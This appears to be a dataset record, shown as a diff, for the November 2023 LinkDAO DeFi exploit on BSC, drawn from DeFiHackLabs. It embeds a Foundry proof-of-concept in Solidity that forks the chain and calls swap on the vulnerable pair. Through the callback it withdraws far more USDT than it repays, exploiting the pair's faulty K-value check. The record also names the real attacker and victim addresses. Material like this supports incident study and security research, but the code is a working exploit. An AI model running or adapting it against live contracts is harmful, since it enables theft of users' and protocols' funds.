@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231115_linkdao",
+  "slug": "linkdao_badkvalueverifi",
+  "vuln_type": "Bad `K` Value Verification",
+  "protocol_name": "LinkDAO",
+  "attack_date": "2023-11-15",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "LinkDAO - Bad `K` Value Verification - Lost: ~$30K - Lost: ~$30K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.13;\n\nimport \"forge-std/Test.sol\";\n\n// @KeyInfo - Total Lost : ~$30K\n// Attacker : https://bscscan.com/address/0xdf6b0200b4e1bc4a310f33df95a9087cc2c79038\n// Attack Contract : https://bscscan.com/address/0x721a66c7767103e7dcacf8440e8dd074edff40a8\n// Vulnerable Contract : https://bscscan.com/address/0x6524a5fd3fec179db3b3c1d21f700da7abe6b0de\n// Attack Tx : https://explorer.phalcon.xyz/tx/bsc/0x4ed59e3013215c272536775a966f4365112997a6eec534d38325be014f2e15ee\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x6524a5fd3fec179db3b3c1d21f700da7abe6b0de#code\n\n// @Analysis\n// Twitter Guy : https://x.com/phalcon_xyz/status/1725058908144746992\n\ninterface IUniswapV2Pair {\n    event Transfer(address indexed from, address indexed to, uint256 value);\n\n    function balanceOf(\n        address owner\n    ) external view returns (uint256);\n    function transfer(address to, uint256 value) external returns (bool);\n\n    event Swap(\n        address indexed sender,\n        uint256 amount0In,\n        uint256 amount1In,\n        uint256 amount0Out,\n        uint256 amount1Out,\n        address indexed to\n    );\n\n    function swap(uint256 amount0Out, uint256 amount1Out, address to, bytes calldata data) external;\n}\n\ncontract LinkDao_exp is Test {\n    address immutable r = address(this);\n\n    receive() external payable {}\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 33_527_744);\n        // vm.createSelectFork(\"https://rpc.ankr.com/bsc\", bytes32(0x4ed59e3013215c272536775a966f4365112997a6eec534d38325be014f2e15ee));\n    }\n\n    IUniswapV2Pair constant x55d3 = IUniswapV2Pair(0x55d398326f99059fF775485246999027B3197955);\n    IUniswapV2Pair constant x6524 = IUniswapV2Pair(0x6524a5Fd3FEc179Db3b3C1d21F700Da7aBE6B0de);\n\n    function test() public {\n        // vm.prank(0xdF6B0200B4e1Bc4a310F33DF95a9087cC2C79038, 0xdF6B0200B4e1Bc4a310F33DF95a9087cC2C79038);\n        x2effb772();\n    }\n\n    function x2effb772() public {\n        x55d3.balanceOf(address(x6524));\n        x6524.swap(29_663_356_140_000_000_000_000, 0, r, hex\"313233\");\n    }\n\n    function xdc6eaaa9() public {\n        x55d3.transfer(address(x6524), 1_000_000_000_000_000_000);\n    }\n\n    fallback() external payable {\n        bytes4 selector = bytes4(msg.data);\n        if (selector == 0xdc6eaaa9) {\n            return xdc6eaaa9();\n        }\n        revert(\"no such function\");\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-11/LinkDao_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$30K"
+  }
+}
